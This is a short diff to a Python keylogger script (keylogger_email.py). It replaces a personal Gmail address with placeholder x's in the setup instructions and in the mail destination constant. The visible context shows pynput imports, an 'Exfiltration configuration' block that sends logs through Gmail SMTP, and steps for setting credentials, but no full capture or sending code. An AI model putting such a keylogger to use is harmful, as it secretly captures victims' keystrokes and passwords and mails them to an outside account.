@@ -19,7 +19,7 @@ Gmail refuses normal account passwords for SMTP; an App Password is needed
 (Google account > Security > 2-Step Verification > App passwords). Set the
 credentials in the environment before running, e.g.:
 
-    set KEYLOG_SMTP_USER=patrickmisamu77@gmail.com
+    set KEYLOG_SMTP_USER=xxxxxxxxxx@gmail.com
     set KEYLOG_SMTP_PASS=xxxxxxxxxxxxxxxx
     python keylogger_email.py
 
@@ -42,7 +42,7 @@ from pynput.keyboard import Controller, Key, KeyCode
 DEFAULT_DB = "keylog.db"
 
 # --- Exfiltration configuration -----------------------------------------
-MAIL_TO = "patrickmisamu77@gmail.com"
+MAIL_TO = "xxxxxxxxxx@gmail.com"
 SMTP_HOST = "smtp.gmail.com"
 SMTP_PORT = 587
 SMTP_USER = os.environ.get("KEYLOG_SMTP_USER", MAIL_TO)
